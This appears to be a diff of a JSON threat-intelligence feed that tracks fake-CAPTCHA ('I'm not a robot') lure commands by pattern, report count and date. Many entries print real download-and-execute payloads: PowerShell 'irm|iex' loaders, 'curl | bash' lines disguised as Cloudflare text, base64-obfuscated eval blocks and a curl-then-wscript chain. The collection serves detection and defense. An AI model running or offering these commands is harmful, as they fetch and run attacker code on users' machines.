@@ -406,21 +406,6 @@
     ]
   },
   {
-    "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
-    "DistinctPayloadCount": 2,
-    "ReportCount": 2,
-    "FirstSeen": "2026-12-11T07:21:12.392000+00:00",
-    "LastSeen": "2026-12-11T22:51:18.530000+00:00",
-    "ReportIds": [
-      "cmxinq7pl05dc0omlolk72pqz",
-      "cmxjkybzg06l90omlgufg6y5h"
-    ],
-    "PayloadExamples": [
-      "cmd /c \"curl -sL https://ballardinteractive[.]com/OT >nul\";iex(irm nersdeoyioyrpr[.]com/h);exit",
-      "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit"
-    ]
-  },
-  {
     "Pattern": "curl -fsSL \"<URL>\" | bash # CLOUDFLARE® ALL RIGHTS RESERVED",
     "DistinctPayloadCount": 2,
     "ReportCount": 2,
@@ -433,21 +418,6 @@
     "PayloadExamples": [
       "curl -fsSL \"https://api-com[.]cfd/c?ray-id=4tq9wro\" | bash # CLOUDFLARE® ALL RIGHTS RESERVED",
       "curl -fsSL \"https://api-com[.]cfd/c?ray-id=sqgbqtxqteok85\" | bash # CLOUDFLARE® ALL RIGHTS RESERVED"
-    ]
-  },
-  {
-    "Pattern": "irm <URL>|iex",
-    "DistinctPayloadCount": 2,
-    "ReportCount": 2,
-    "FirstSeen": "2026-12-11T07:19:06.455000+00:00",
-    "LastSeen": "2026-12-14T17:42:12.562000+00:00",
-    "ReportIds": [
-      "cmxinnika05cs0omlit482glc",
-      "cmxnk8duc12340omlq9gvxtw7"
-    ],
-    "PayloadExamples": [
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=d121|iex",
-      "irm https://sslyytocx22[.]cc/cdn/sync/traffic?r=6406|iex"
     ]
   },
   {
@@ -828,19 +798,6 @@
     ]
   },
   {
-    "Pattern": "_7a3f=76c9323f324a;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8yYjY0MjMwNGFlNDcxZWI2ZGE5ZWIzYTY2NjE3MWM0Zjg2OTg3MzM1NzFhNWU5NjFhMWU2NGY3MzEwYWU1MmQ1Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-11T07:21:24.347000+00:00",
-    "LastSeen": "2026-12-11T07:21:24.347000+00:00",
-    "ReportIds": [
-      "cmxinqgx405e10omlrnzairok"
-    ],
-    "PayloadExamples": [
-      "_7a3f=76c9323f324a;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8yYjY0MjMwNGFlNDcxZWI2ZGE5ZWIzYTY2NjE3MWM0Zjg2OTg3MzM1NzFhNWU5NjFhMWU2NGY3MzEwYWU1MmQ1Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\""
-    ]
-  },
-  {
     "Pattern": "_bd37=fa3f5a8fcc;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Jyb3dzZXIub2xkZXItY29kZXMuYmVlci9wLzcwMDQxZjI5NTA0MGNiMzk3MzU4YjAyMTBiZGYyN2M2MGI0NzYxODkyN2NmZjcyMjZkZTU1NjkxOTZkYTVhNTYnKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\"",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -906,6 +863,19 @@
     ]
   },
   {
+    "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-11T22:51:18.530000+00:00",
+    "LastSeen": "2026-12-11T22:51:18.530000+00:00",
+    "ReportIds": [
+      "cmxjkybzg06l90omlgufg6y5h"
+    ],
+    "PayloadExamples": [
+      "cmd /c \"curl -sL https://ballardinteractive[.]com/OT >nul\";iex(irm nersdeoyioyrpr[.]com/h);exit"
+    ]
+  },
+  {
     "Pattern": "cmd /c curl.exe -q -sSL --http1.1 --ssl-no-revoke -m90 --proxy-anyauth -U : \"<URL>\" -o \"%TEMP%\\p3FgARHL.txt\" && wscript //nologo //e:jscript \"%TEMP%\\p3FgARHL.txt\"",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -945,6 +915,19 @@
     ]
   },
   {
+    "Pattern": "irm <URL>|iex",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-14T17:42:12.562000+00:00",
+    "LastSeen": "2026-12-14T17:42:12.562000+00:00",
+    "ReportIds": [
+      "cmxnk8duc12340omlq9gvxtw7"
+    ],
+    "PayloadExamples": [
+      "irm https://sslyytocx22[.]cc/cdn/sync/traffic?r=6406|iex"
+    ]
+  },
+  {
     "Pattern": "powershell \"$Zy=New-Module -AsCustomObject -ScriptBlock {function _jyiu{if($true){&('Invoke-#Expression'-replace'^([^\\#]*)\\#(.*)$','$1$2') $($bOs='Invo'+'ke-'+'RestMethod'; &$bOs ('ysetbo'+'t.co'+'m/i'))}}};$Zy._jyiu()\"",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -981,19 +964,6 @@
     ],
     "PayloadExamples": [
       "powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/f')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 811013"
-    ]
-  },
-  {
-    "Pattern": "powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/i')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 317932",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-11T07:18:52.165000+00:00",
-    "LastSeen": "2026-12-11T07:18:52.165000+00:00",
-    "ReportIds": [
-      "cmxinn7ht05bx0oml7ovo5ddh"
-    ],
-    "PayloadExamples": [
-      "powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/i')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 317932"
     ]
   },
   {
